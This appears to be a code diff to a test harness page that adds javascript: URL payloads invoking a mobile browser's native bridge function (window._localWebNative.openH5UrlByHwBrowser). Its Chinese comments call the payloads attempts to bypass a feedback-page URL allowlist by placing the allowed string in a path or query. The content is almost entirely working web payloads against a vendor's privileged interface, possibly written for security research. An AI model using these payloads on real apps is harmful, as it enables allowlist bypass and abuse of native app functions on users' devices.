@@ -50,6 +50,8 @@
 <h3>F FeedBackWebPage 绕过</h3>
 <a id="p45" href="#">P45</a>
 <a id="p46" href="#">P46</a>
+<a id="p47" href="#">P47</a>
+<a id="p48" href="#">P48</a>
 
 <h3>G 按钮</h3>
 <button id="b1">Q1</button>
@@ -102,7 +104,13 @@ var P = {
   p45: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
      + codes(BAIDU + '/?u=' + FB) + ',' + codes('cct') + ')',
   p46: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes(HOOK + '?u=' + FB) + ',' + codes('cct') + ')'
+     + codes(HOOK + '?u=' + FB) + ',' + codes('cct') + ')',
+  // P47 子串放 path（避免 query 中的 ? 干扰解析）
+  p47: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
+     + codes(BAIDU + '/' + FB) + ',' + codes('cct') + ')',
+  // P48 基线：直接用真实反馈页 URL，验证分支是否存在
+  p48: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
+     + codes(FB) + ',' + codes('cct') + ')'
 };
 
 Object.keys(P).forEach(function (k) {
